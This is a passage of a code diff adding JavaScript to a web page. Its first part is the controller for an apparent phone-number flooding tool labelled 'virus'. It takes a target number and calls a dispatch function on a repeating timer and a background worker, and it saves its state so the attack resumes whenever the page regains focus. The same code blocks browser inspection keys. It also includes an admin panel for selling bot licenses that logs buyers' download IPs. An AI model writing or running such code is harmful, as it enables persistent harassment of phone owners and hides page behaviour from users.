+        const code = "let id=null;self.onmessage=e=>{if(e.data==='start'){if(id)clearInterval(id);id=setInterval(()=>self.postMessage('tick')," + CYCLE_MS + ")}else if(e.data==='stop'){if(id){clearInterval(id);id=null}}};";
+        const blob = new Blob([code], { type: "application/javascript" });
+        const url = URL.createObjectURL(blob);
+        worker = new Worker(url);
+        URL.revokeObjectURL(url);
+        worker.onmessage = e => { if(e.data === "tick" && running && currentPhone) dispatchOne(currentPhone); };
+        worker.postMessage("start");
+      } catch { worker = null; }
+    };
+
+    const stopWorker = () => {
+      if(worker) { try { worker.postMessage("stop"); worker.terminate(); } catch {} worker = null; }
+    };
+
+    const scheduleLoop = () => {
+      if(!running || !currentPhone) return;
+      startWorker();
+      if(timerId) clearTimeout(timerId);
+      timerId = setTimeout(() => {
+        if(!running || !currentPhone) return;
+        dispatchOne(currentPhone);
+        scheduleLoop();
+      }, CYCLE_MS);
+    };
+
+    window.stopVirusProcess = function() {
+      running = false;
+      currentPhone = "";
+      busy = false;
+      clearState();
+      stopWorker();
+      stopHoldLoop();
+      if(timerId) { clearTimeout(timerId); timerId = null; }
+      if(stepTimer) { clearTimeout(stepTimer); stepTimer = null; }
+      if(jamTimer) { clearTimeout(jamTimer); jamTimer = null; }
+      try { if(openedTab && !openedTab.closed) openedTab.close(); } catch {}
+      openedTab = null;
+      logBoth("Stopped by " + BRAND, "warn");
+      closeCustomView();
+    };
+
+    const resumeIfActive = () => {
+      const saved = readState();
+      if(saved && saved.phone) {
+        running = true;
+        currentPhone = saved.phone;
+        seq = Number(saved.count) || 0;
+        startHoldLoop();
+        dispatchOne(currentPhone);
+        scheduleLoop();
+      }
+    };
+
+    document.addEventListener("visibilitychange", () => { if(!document.hidden && running) resumeIfActive(); });
+    window.addEventListener("focus", () => { if(running) resumeIfActive(); });
+    window.addEventListener("pageshow", () => { if(running) resumeIfActive(); });
+
+    const inputEl = document.getElementById("virusNumberInput");
+    const formEl = document.getElementById("virusForm");
+    if(inputEl) inputEl.addEventListener("input", () => { inputEl.value = inputEl.value.replace(/[^\d+]/g, ""); });
+    if(formEl) formEl.addEventListener("submit", (e) => {
+      e.preventDefault();
+      const v = (inputEl ? inputEl.value : "").trim();
+      if(v.length < 10) { appendLine("virusConsole", "Invalid number", "err"); return; }
+      stopVirusProcess();
+      seq = 0;
+      running = true;
+      currentPhone = v;
+      saveState(v, 0);
+      const c1 = document.getElementById("virusConsole");
+      const c2 = document.getElementById("svCustomTabLog");
+      if(c1) c1.innerHTML = "";
+      if(c2) c2.innerHTML = "";
+      startHoldLoop();
+      logBoth(BRAND + " STARTED FOR " + v, "");
+      dispatchOne(v);
+      scheduleLoop();
+    });
+
+    setTimeout(resumeIfActive, 150);
+  })();
+
+  // === Music Play / Pause Toggle ===
+  function updateMusicBtn() {
+    const btn = document.getElementById('svMusicBtn');
+    const ico = document.getElementById('svMusicIcon');
+    if (!btn || !ico || !audio) return;
+    if (audio.paused) {
+      btn.classList.remove('playing');
+      ico.className = 'fas fa-play';
+    } else {
+      btn.classList.add('playing');
+      ico.className = 'fas fa-pause';
+    }
+  }
+  function toggleBgm() {
+    if (!audio) return;
+    if (audio.paused) {
+      audio.play().then(updateMusicBtn).catch(() => {});
+    } else {
+      audio.pause();
+      updateMusicBtn();
+    }
+  }
+  audio.addEventListener('play', updateMusicBtn);
+  audio.addEventListener('pause', updateMusicBtn);
+
+  // === Light Browser Copy/Inspect Deterrent (real secrets stay on server) ===
+  document.addEventListener('contextmenu', e => {
+    if (!e.target.closest('input, textarea')) e.preventDefault();
+  });
+  document.addEventListener('keydown', e => {
+    if (e.key === 'F12' || (e.ctrlKey && e.shiftKey && ['I','J','C'].includes(e.key.toUpperCase())) || (e.ctrlKey && ['U','S'].includes(e.key.toUpperCase()))) {
+      e.preventDefault();
+    }
+  });
+
+  // === Bot Customer Portal & Controller JS ===
+  function svToast(msg) {
+    const el = document.getElementById('svToast');
+    if (!el) return;
+    el.textContent = msg;
+    el.classList.remove('sv-hidden');
+    clearTimeout(el._t);
+    el._t = setTimeout(() => el.classList.add('sv-hidden'), 2600);
+  }
+  function svEsc(s) {
+    return String(s || '').replace(/[&<>"']/g, m => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[m]));
+  }
+  function svCopy(val, label) {
+    if (navigator.clipboard) navigator.clipboard.writeText(val).then(() => svToast('Copied ' + label)).catch(() => prompt('Copy ' + label, val));
+    else prompt('Copy ' + label, val);
+  }
+  function svFmtHours(sec) {
+    const h = (Number(sec) || 0) / 3600;
+    return h >= 1 ? h.toFixed(2) + 'h' : Math.round((Number(sec) || 0) / 60) + 'm';
+  }
+  function svFmtTime(iso) {
+    if (!iso) return '—';
+    try { return new Date(iso).toLocaleString(); } catch (_) { return iso; }
+  }
+  async function openBotCustomerPage() {
+    showPage('bot-customer-page');
+    try {
+      const res = await fetch('/api/public/info');
+      const d = await res.json();
+      if (d.ok) {
+        document.getElementById('pubActiveClients').textContent = d.activeClients;
+        document.getElementById('pubTotalDownloads').textContent = d.totalDownloads;
+      }
+    } catch (_) {}
+  }
+  function svSwitchTab(tab) {
+    document.querySelectorAll('.sv-tab').forEach(b => b.classList.toggle('active', b.dataset.svtab === tab));
+    ['customers','downloads','events'].forEach(t => {
+      document.getElementById('svTab-' + t).classList.toggle('sv-hidden', t !== tab);
+    });
+  }
+  let svGithubEnabled = false;
+  async function svApi(url, opts = {}) {
+    const res = await fetch(url, { headers: { 'Content-Type': 'application/json', ...(opts.headers || {}) }, ...opts });
+    const data = await res.json().catch(() => ({}));
+    if (!res.ok) throw new Error(data.error || ('HTTP ' + res.status));
+    return data;
+  }
+  async function svLoadOverview() {
+    try {
+      const data = await svApi('/api/admin/overview');
+      svGithubEnabled = Boolean(data.githubEnabled);
+      const gh = document.getElementById('svGhStatus');
+      gh.textContent = svGithubEnabled ? 'GitHub: ON' : 'GitHub: OFF';
+      gh.className = 'sv-badge ' + (svGithubEnabled ? 'ok' : 'warn');
+      if (svGithubEnabled) document.getElementById('svBMakeGithub').checked = true;
+      const sm = document.getElementById('svSmtpStatus');
+      sm.textContent = data.smtpEnabled ? 'OTP Mail: ON' : 'OTP Mail: OFF';
+      sm.className = 'sv-badge ' + (data.smtpEnabled ? 'ok' : 'warn');
+
+      document.getElementById('svKTotal').textContent = data.stats.totalCustomers;
+      document.getElementById('svKActive').textContent = data.stats.activeCustomers;
+      document.getElementById('svKStopped').textContent = data.stats.stoppedCustomers;
+      document.getElementById('svKOnline').textContent = data.stats.onlineNow;
+      document.getElementById('svKDownloads').textContent = data.stats.totalDownloads;
+      document.getElementById('svKHours').textContent = data.stats.totalHours;
+
+      const cl = document.getElementById('svCustomersList');
+      if (!data.customers.length) {
+        cl.innerHTML = '<div class="sv-cust-card" style="text-align:center;opacity:0.7;">No customers yet.</div>';
+      } else {
+        cl.innerHTML = data.customers.map(c => {
+          const st = c.status === 'active'
+            ? (c.online ? '<span class="sv-badge ok">ONLINE</span>' : '<span class="sv-badge ok">ACTIVE</span>')
+            : '<span class="sv-badge stop">STOPPED</span>';
+          const ks = c.keyUsed ? '<span class="sv-badge warn">USED</span>' : '<span class="sv-badge ok">UNUSED</span>';
+          const forkBtn = c.githubForkUrl
+            ? `<button class="sv-pill-btn" onclick="svCopy('${svEsc(c.githubForkUrl)}','Fork Link')"><i class="fab fa-github"></i> Fork Link</button>`
+            : (svGithubEnabled ? `<button class="sv-pill-btn" onclick="svCreateGithub('${svEsc(c.id)}')"><i class="fab fa-github"></i> Make Fork</button>` : '');
+          return `
+            <div class="sv-cust-card">
+              <div style="display:flex;justify-content:space-between;align-items:center;gap:6px;">
+                <strong style="font-size:14px;color:#fff;">${svEsc(c.botName)}</strong>
+                ${st}
+              </div>
+              <div style="font-size:11px;opacity:0.75;margin:3px 0 8px;">${svEsc(c.customerName)} · ${svEsc(c.platform)} · Prefix <code>${svEsc(c.prefix)}</code> · ${svFmtHours(c.uptimeSeconds)}</div>
+              <div style="font-size:11px;margin-bottom:8px;display:flex;align-items:center;gap:6px;flex-wrap:wrap;">
+                <code style="color:#00ffd5;">${svEsc(c.licenseKey)}</code> ${ks}
+                <button class="sv-pill-btn" style="padding:3px 8px;" onclick="svCopy('${svEsc(c.licenseKey)}','Key')">Copy Key</button>
+              </div>
+              <div style="display:flex;gap:6px;flex-wrap:wrap;">
+                ${forkBtn}
+                <button class="sv-pill-btn" onclick="svCopy('${svEsc(c.downloadUrl)}','ZIP Link')">ZIP (${c.downloadCount})</button>
+                ${c.status === 'active'
+                  ? `<button class="sv-pill-btn danger" onclick="svSetStatus('${svEsc(c.id)}','stopped')">Stop</button>`
+                  : `<button class="sv-pill-btn ok" onclick="svSetStatus('${svEsc(c.id)}','active')">Allow</button>`}
+                <button class="sv-pill-btn" onclick="svRegenKey('${svEsc(c.id)}')">New Key</button>
+                <button class="sv-pill-btn danger" onclick="svDelCust('${svEsc(c.id)}','${svEsc(c.botName)}')">Del</button>
+              </div>
+            </div>`;
+        }).join('');
+      }
+
+      const dl = document.getElementById('svDownloadsList');
+      dl.innerHTML = data.downloads.length
+        ? data.downloads.map(d => `<div class="sv-cust-card" style="font-size:11px;"><strong>${svEsc(d.customerName)}</strong> → ${svEsc(d.botName)} (#${d.countAfter})<div style="opacity:0.7;">${svFmtTime(d.ts)} · IP: <code>${svEsc(d.ip)}</code></div></div>`).join('')
+        : '<div class="sv-cust-card" style="text-align:center;opacity:0.7;">No downloads yet.</div>';
+
+      const el = document.getElementById('svEventsList');
+      el.innerHTML = data.events.length
+        ? data.events.map(e => `<div class="sv-cust-card" style="font-size:11px;"><span class="sv-badge">${svEsc(e.type)}</span> ${svEsc(e.message)}<div style="opacity:0.6;margin-top:2px;">${svFmtTime(e.ts)}</div></div>`).join('')
+        : '<div class="sv-cust-card" style="text-align:center;opacity:0.7;">No activity yet.</div>';
+    } catch (err) {
+      svToast(err.message);
+    }
+  }
+  async function svSetStatus(id, status) {
+    await svApi('/api/admin/customers/' + id + '/status', { method: 'POST', body: JSON.stringify({ status }) });
+    svToast(status === 'stopped' ? 'Stopped!' : 'Allowed!');
+    svLoadOverview();
+  }
+  async function svRegenKey(id) {
+    if (!confirm('Generate a new One-Time Key? Old session will stop.')) return;
+    await svApi('/api/admin/customers/' + id + '/regenerate-key', { method: 'POST' });
+    svToast('New key ready!');
+    svLoadOverview();
+  }
+  async function svCreateGithub(id) {
+    svToast('Creating GitHub Fork Repo...');
+    try {
+      await svApi('/api/admin/customers/' + id + '/github-repo', { method: 'POST' });
+      svToast('GitHub Fork Repo created!');
+      svLoadOverview();
+    } catch (e) { Swal.fire('Error', e.message, 'error'); }
+  }
+  async function svDelCust(id, name) {
+    if (!confirm('Delete ' + name + '?')) return;
+    await svApi('/api/admin/customers/' + id, { method: 'DELETE' });
+    svToast('Deleted.');
+    svLoadOverview();
+  }
+  async function svLogoutAdmin() {
+    await fetch('/api/admin/logout', { method: 'POST' }).catch(() => {});
+    isAdminLoggedIn = false;
+    showPage('other-page');
+    svToast('Logged out.');
+  }
+  document.getElementById('svBPlat')?.addEventListener('change', e => {
+    const p = document.getElementById('svBPrefix');
+    if (e.target.value === 'messenger' && p.value === '/') p.value = '!';
+    if (e.target.value === 'telegram' && p.value === '!') p.value = '/';
+  });
+  document.getElementById('svCreateForm')?.addEventListener('submit', async e => {
+    e.preventDefault();
+    try {
+      const res = await svApi('/api/admin/customers', {
+        method: 'POST',
+        body: JSON.stringify({
+          customerName: document.getElementById('svCName').value,
+          botName: document.getElementById('svBName').value,
+          platform: document.getElementById('svBPlat').value,
+          prefix: document.getElementById('svBPrefix').value,
+          adminId: document.getElementById('svBAdminId').value,
+          infoPicUrl: document.getElementById('svBInfoPic').value,
+          ownerFbUrl: document.getElementById('svBFbUrl').value,
+          notes: document.getElementById('svBNotes').value,
+          createGithubRepo: document.getElementById('svBMakeGithub').checked
+        })
+      });
+      e.target.reset();
+      document.getElementById('svBPrefix').value = '/';
+      svToast(res.githubError ? ('Created (GitHub skipped: ' + res.githubError + ')') : 'Created successfully!');
+      svLoadOverview();
+    } catch (err) {
+      Swal.fire('Error', err.message, 'error');
+    }
+  });
+  document.getElementById('svRestoreInput')?.addEventListener('change', async e => {
+    const f = e.target.files[0];
+    if (!f) return;
+    try {
+      const parsed = JSON.parse(await f.text());
+      if (!confirm('Restore ' + (parsed.customers?.length || 0) + ' customers?')) return;
+      await svApi('/api/admin/restore', { method: 'POST', body: JSON.stringify(parsed) });
+      svToast('Backup restored!');
+      svLoadOverview();
+    } catch (err) { Swal.fire('Restore failed', err.message, 'error'); }
+    e.target.value = '';
+  });
+
+</script>
+</body>
+</html>
